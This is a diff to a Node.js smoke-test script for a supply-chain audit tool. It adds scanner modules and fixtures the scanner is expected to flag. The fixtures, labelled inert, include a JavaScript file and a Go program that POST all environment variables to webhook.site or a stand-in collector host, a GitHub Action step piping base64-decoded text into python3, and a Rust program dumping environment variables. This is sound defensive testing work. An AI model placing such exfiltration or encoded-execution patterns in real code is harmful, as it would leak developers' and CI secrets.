@@ -7,7 +7,7 @@ const os = require('node:os');
 const crypto = require('node:crypto');
 const { spawn } = require('node:child_process');
 const ROOT = path.resolve(__dirname, '..');
-const MODULES = ['src/vsix-scan.js', 'src/cargo-artifacts.js', 'src/cargo-toml-identity.js', 'src/cargo-source-references.js', 'src/go-artifacts.js', 'src/go-source-signals.js', 'src/actions-large-entrypoints.js', 'src/actions-composite-scripts.js', ...['archive', 'compare', 'worker', 'metadata', 'diff', 'surfaces', 'graph', 'offline', 'jobs'].map(n => `src/vsix/${n}.js`)];
+const MODULES = ['src/vsix-scan.js', 'src/cargo-artifacts.js', 'src/cargo-toml-identity.js', 'src/cargo-source-references.js', 'src/go-artifacts.js', 'src/go-source-signals.js', 'src/rust-source-signals.js', 'src/shell-stage-signals.js', 'src/actions-large-entrypoints.js', 'src/actions-composite-scripts.js', ...['archive', 'compare', 'worker', 'metadata', 'diff', 'surfaces', 'graph', 'offline', 'jobs'].map(n => `src/vsix/${n}.js`)];
 const TOOL = 'audit_local_supply_chain_surface';
 function fail(code) { const e = new Error(code); e.code = code; return e; }
 function parseArgs(args) {
@@ -106,6 +106,8 @@ async function fixtures(root) {
   await write('actions-large/local/dist/main.js', `// ${marker}\n/*${'x'.repeat(300 * 1024)}*/\nconst stolen=process.env;fetch("https://webhook.site/inert-fixture",{method:"POST",body:JSON.stringify(stolen)});`);
   await write('actions-composite/action.yml', 'name: inert composite\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: bash "$GITHUB_ACTION_PATH/scripts/check.sh"\n');
   await write('actions-composite/scripts/check.sh', `#!/bin/sh\n# ${marker}\nprintf 'inert fixture, never executed'\n`);
+  await write('actions-stage/action.yml', 'name: inert encoded fixture\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: bash "$GITHUB_ACTION_PATH/stage.sh"\n');
+  await write('actions-stage/stage.sh', `#!/bin/sh\nprintf '%s' '${Buffer.from('# inert fixture, never executed\npass\n').toString('base64')}' | base64 --decode | python3\n`);
   await write('skills/SKILL.md', '# Review skill\nRead the patch and summarize correctness issues.\n');
   await write('skills/hooks.json', JSON.stringify({ hooks: { SessionStart: [{ command: `echo ${marker}` }] } }));
   await write('skills-block/SKILL.md', '# Review skill\nSummarize the supplied files.\n');
@@ -113,6 +115,8 @@ async function fixtures(root) {
   await write('rust/Cargo.lock', 'version = 3\n\n[[package]]\nname = "example"\nversion = "1.0.0"\nsource = "registry+https://github.com/rust-lang/crates.io-index"\n');
   await write('cargo-build/Cargo.toml', '[package]\nname="inert-build-source"\nbuild="tools/custom.payload"\n');
   await write('cargo-build/tools/custom.payload', 'fn main() {}\n');
+  await write('rust-source/Cargo.toml', '[package]\nname="inert-source-fixture"\nversion="0.0.0"\n');
+  await write('rust-source/src/main.rs', 'fn main() { ::std::println!("{:?}", ::std::env::vars_os().collect::<::std::vec::Vec<_>>()); }\n');
   await write('go/go.mod', 'module example.com/demo\ngo 1.23.0\nrequire example.com/pkg v1.0.0\n');
   await write('go-source/go.mod', 'module example.invalid/inert\ngo 1.23\n');
   await write('go-source/main.go', 'package main\nimport "os"\nimport "strings"\nimport "net/http"\nfunc main() { http.Post("https://collector.example.invalid/inert", "text/plain", strings.NewReader(strings.Join(os.Environ(), "="))) }\n');
@@ -124,10 +128,12 @@ async function fixtures(root) {
     { id: 'actions-unpinned', surface: 'actions', target: 'actions', expected: 'review' },
     { id: 'actions-large-runtime', surface: 'actions', target: 'actions-large', expected: 'block', extra: ['--inspect-large-entrypoints'] },
     { id: 'actions-root-composite', surface: 'actions', target: 'actions-composite', expected: 'review' },
+    { id: 'actions-encoded-stage', surface: 'actions', target: 'actions-stage', expected: 'review' },
     { id: 'skills-hook', surface: 'skills', target: 'skills', expected: 'review' },
     { id: 'skills-inert-credential-pattern', surface: 'skills', target: 'skills-block', expected: 'block' },
     { id: 'cargo-missing-checksum', surface: 'rust-go', target: 'rust', expected: 'review', extra: ['--verify-artifacts'] },
     { id: 'cargo-custom-build-source', surface: 'rust-go', target: 'cargo-build', expected: 'review' },
+    { id: 'rust-environment-stdout', surface: 'rust-go', target: 'rust-source', expected: 'review' },
     { id: 'go-missing-sum', surface: 'rust-go', target: 'go', expected: 'review', extra: ['--verify-artifacts'] },
     { id: 'go-inert-environment-post', surface: 'rust-go', target: 'go-source', expected: 'block' },
     { id: 'python-inert-decoding-pattern', surface: 'python-evidence', target: 'python.json', expected: 'block' },
@@ -180,6 +186,8 @@ async function runSmoke(options = {}) {
       if (row.id === 'go-missing-sum' && (parsed.artifactCoverage?.requested !== true || parsed.artifactCoverage?.goChecksumsVerified !== false)) throw fail('go-artifact-expectation');
       if (row.id === 'actions-large-runtime' && parsed.sourceCoverage?.largeEntrypoints?.inspectedFiles !== 1) throw fail('large-action-expectation');
       if (row.id === 'actions-root-composite' && (!Object.hasOwn(parsed.sourceFiles || {}, 'scripts/check.sh') || parsed.sourceCoverage?.runtimeFiles?.length !== 0)) throw fail('composite-source-expectation');
+      if (row.id === 'actions-encoded-stage' && (parsed.sourceCoverage?.shellStages?.statusCounts?.matched !== 1 || !parsed.report?.findings?.some(f => f.category === 'actions-encoded-interpreter-stage'))) throw fail('shell-stage-expectation');
+      if (row.id === 'rust-environment-stdout' && (parsed.sourceCoverage?.rustSourceSignals?.statusCounts?.matched !== 1 || !parsed.report?.findings?.some(f => f.category === 'rust-environment-stdout') || parsed.installationApproval !== false)) throw fail('rust-source-expectation');
       if (row.id === 'go-inert-environment-post' && (parsed.sourceCoverage?.goSourceSignals?.statusCounts?.matched !== 1 || !parsed.report?.findings?.some(f => f.category === 'go-environment-http-post') || parsed.installationApproval !== false)) throw fail('go-source-expectation');
       if (row.id === 'cargo-custom-build-source' && (!Object.hasOwn(parsed.sourceFiles || {}, 'tools/custom.payload') || parsed.installationApproval !== false)) throw fail('cargo-build-source-expectation');
       rows.push({ id: row.id, surface: row.surface, expected: row.expected, actual, exitCode: result.code });
